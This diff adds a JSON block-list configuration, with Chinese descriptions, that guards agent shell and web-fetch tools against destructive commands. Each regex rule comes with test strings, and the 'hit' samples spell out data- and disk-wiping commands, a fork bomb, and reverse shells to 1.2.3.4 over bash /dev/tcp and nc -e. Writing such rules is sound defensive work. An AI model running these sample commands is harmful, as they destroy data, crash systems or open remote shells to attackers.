@@ -1,0 +1,183 @@
+{
+  "version": 1,
+  "scope": [
+    "bash",
+    "pwsh",
+    "web_fetch"
+  ],
+  "rules": [
+    {
+      "id": "db-destroy",
+      "priority": 20,
+      "name": "数据库/表销毁",
+      "detail": "DROP DATABASE/TABLE、TRUNCATE、dropDatabase/dropCollection、deleteMany({})、FLUSHALL/FLUSHDB；对应 §0 不可逆或业务中断。",
+      "match": "regex",
+      "pattern": "\\bDROP\\s+(?:DATABASE|TABLE|SCHEMA|INDEX|VIEW|TABLESPACE|USER|ROLE|FUNCTION|PROCEDURE|TRIGGER|EVENT)\\b|\\bTRUNCATE\\s+(?:TABLE\\s+)?[\\w`\"]|\\.(?:dropDatabase|dropCollection)\\s*\\(|\\.(?:deleteMany|remove)\\s*\\(\\s*\\{\\s*\\}\\s*\\)|\\b(?:FLUSHALL|FLUSHDB)\\b",
+      "policy": "block",
+      "enabled": true,
+      "hit": [
+        "DROP TABLE users",
+        "redis-cli FLUSHALL",
+        "db.dropDatabase()"
+      ],
+      "miss": [
+        "SELECT * FROM users",
+        "GET /api/users",
+        "redis-cli INFO"
+      ]
+    },
+    {
+      "id": "disk-destroy",
+      "priority": 21,
+      "name": "磁盘格式化/覆写/擦除",
+      "detail": "mkfs/shred/wipe/wipefs 指向 /dev，或 dd of=/dev/*；对应 §0 不可逆或业务中断。",
+      "match": "regex",
+      "pattern": "\\b(?:mkfs(?:\\.\\w+)?|shred|wipe|wipefs)\\b[^\\n]{0,160}/dev/[a-z]|\\bdd\\b[^\\n]{0,160}\\bof=\\s*[\"']?/dev/(?:sd[a-z]|vd[a-z]|hd[a-z]|nvme|mmcblk|disk|mapper/|dm-|loop|md)",
+      "policy": "block",
+      "enabled": true,
+      "hit": [
+        "mkfs.ext4 /dev/sda1",
+        "dd if=/dev/zero of=/dev/nvme0n1"
+      ],
+      "miss": [
+        "dd if=./input.bin of=./output.bin",
+        "ls /dev"
+      ]
+    },
+    {
+      "id": "system-shutdown",
+      "priority": 22,
+      "name": "系统关机/重启",
+      "detail": "shutdown/reboot/halt/poweroff、init 0|6、systemctl reboot|poweroff|halt；对应 §0 不可逆或业务中断。",
+      "match": "regex",
+      "pattern": "(?:^|[;&|(]\\s*|\\b(?:sudo|doas)\\s+)(?:[^\\s;&|(]{0,256}/)?(?:shutdown|reboot|halt|poweroff)\\b|\\b(?:init|telinit)\\s+[06]\\b|\\bsystemctl\\s+(?:reboot|poweroff|halt)\\b",
+      "policy": "block",
+      "enabled": true,
+      "hit": [
+        "shutdown -h now",
+        "systemctl reboot",
+        "sudo poweroff"
+      ],
+      "miss": [
+        "systemctl status nginx",
+        "systemctl --version",
+        "init --help"
+      ]
+    },
+    {
+      "id": "system-directory-delete",
+      "priority": 23,
+      "name": "系统关键路径删除",
+      "detail": "rm 指向 /etc /bin /usr /boot /var /root / 或 $HOME/*；普通工作区清理放行；对应 §0 不可逆或业务中断。",
+      "match": "regex",
+      "pattern": "\\brm\\b[^\\n;|&]{0,240}\\s+[\"']?(?:/(?:etc|bin|sbin|usr|boot|lib|lib64|sys|proc|dev|root|var)(?=[/*{\\s\"'`;|&]|$)|/(?=[*{\\s\"'`;|&]|$)|(?:~|\\$HOME|\\$\\{HOME\\})(?:/\\*|/)?(?=[\\s\"'`;|&]|$))",
+      "policy": "block",
+      "enabled": true,
+      "hit": [
+        "rm -rf /etc",
+        "rm -rf /",
+        "rm -rf $HOME"
+      ],
+      "miss": [
+        "rm -rf ./build",
+        "rm report.tmp",
+        "rm -rf node_modules"
+      ]
+    },
+    {
+      "id": "mass-delete",
+      "priority": 24,
+      "name": "批量删除/清空特征",
+      "detail": "curl/wget -X DELETE 指向 /*、/_all、/_delete_by_query，或 fsutil/format 卷；对应 §0 不可逆或业务中断、批量数据写入类。",
+      "match": "regex",
+      "pattern": "\\b(?:curl|wget)\\b[^\\n;|&]{0,200}(?:-X\\s*[\"']?DELETE\\b|--(?:request|method)[=\\s]+[\"']?DELETE\\b|-x\\s*[\"']?DELETE\\b)[^\\n;|&]{0,200}https?://[^\\s\"'`]{1,300}/(?:/\\*|\\*|_all|_delete_by_query)(?=[/?#\"'\\s]|$)|\\b(?:diskpart|format\\s+[A-Za-z]:|Remove-Item\\s+[^\\n]{0,120}-Recurse[^\\n]{0,120}(?:C:\\\\Windows|/etc|/usr))\\b|-X\\s*DELETE\\b[^\\n;|&]{0,200}https?://[^\\s\\\"'`]{1,300}/(?:/\\*|\\*|_all|_delete_by_query)(?=[/?#\\\"'\\s]|$)",
+      "policy": "block",
+      "enabled": true,
+      "hit": [
+        "curl -X DELETE http://example/_all",
+        "wget --method=DELETE http://example/*",
+        "-X DELETE http://example/_all"
+      ],
+      "miss": [
+        "curl http://example/api/health",
+        "curl -X GET http://example/_all",
+        "Remove-Item ./tmp -Recurse",
+        "-X GET http://example/_all"
+      ]
+    },
+    {
+      "id": "system-mass-kill",
+      "priority": 25,
+      "name": "全局进程终止",
+      "detail": "kill -1 / killall5；普通单进程清理放行；对应 §0 不可逆或业务中断。",
+      "match": "regex",
+      "pattern": "\\bkill\\s+(?:[^\\n;|&]{0,80}\\s)?-1(?=\\s*(?:$|[;|&\"']))|\\bkillall5\\b",
+      "policy": "block",
+      "enabled": true,
+      "hit": [
+        "kill -1",
+        "killall5"
+      ],
+      "miss": [
+        "kill 1234",
+        "kill -9 4321"
+      ]
+    },
+    {
+      "id": "firewall-flush",
+      "priority": 26,
+      "name": "防火墙/路由清空",
+      "detail": "iptables -F / --flush、nft flush ruleset、ip route flush；对应 §0 生产或控制面变更。",
+      "match": "regex",
+      "pattern": "\\biptables\\b[^\\n]{0,120}(?:-F\\b|--flush\\b)|\\bnft\\b[^\\n]{0,80}\\bflush\\s+ruleset\\b|\\bip\\s+route\\s+flush\\b",
+      "policy": "block",
+      "enabled": true,
+      "hit": [
+        "iptables -F",
+        "nft flush ruleset",
+        "ip route flush cache"
+      ],
+      "miss": [
+        "iptables -L -n",
+        "nft list ruleset",
+        "ip route show"
+      ]
+    },
+    {
+      "id": "resource-exhaustion",
+      "priority": 27,
+      "name": "资源耗尽型调用",
+      "detail": "fork bomb、ulimit 无限、yes| 无限管道特征；对应 §0 不可逆或业务中断。",
+      "match": "regex",
+      "pattern": ":\\(\\)\\s*\\{\\s*:\\|\\s*:&\\s*\\}\\s*;\\s*:|\\bulimit\\s+-[a-z]\\s+unlimited\\b",
+      "policy": "block",
+      "enabled": true,
+      "hit": [
+        ":(){ :|:& };:",
+        "ulimit -n unlimited"
+      ],
+      "miss": [
+        "ulimit -n 1024",
+        "echo 'fork while(1)'"
+      ]
+    },
+    {
+      "id": "reverse-shell",
+      "priority": 28,
+      "name": "反弹 shell 命令串",
+      "detail": "bash -i >& /dev/tcp|/dev/udp、nc -e /bin/sh、powershell 编码反向连接特征；对应 §0 持久化/信任变更的稳定文本特征。",
+      "match": "regex",
+      "pattern": ">/dev/(?:tcp|udp)/|(?:^|[;&|\\s])nc(?:at)?\\b[^\\n]{0,80}\\s-e\\s*[\"']?/(?:bin/(?:sh|bash)|usr/bin/|windows/system32)|\\bbash\\s+-i\\b[^\\n]{0,80}>&",
+      "policy": "block",
+      "enabled": true,
+      "hit": [
+        "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1",
+        "nc -e /bin/sh 1.2.3.4 4444"
+      ],
+      "miss": [
+        "nc -vz 127.0.0.1 443",
+        "bash -i -c 'echo ok'"
+      ]
+    }
+  ]
+}
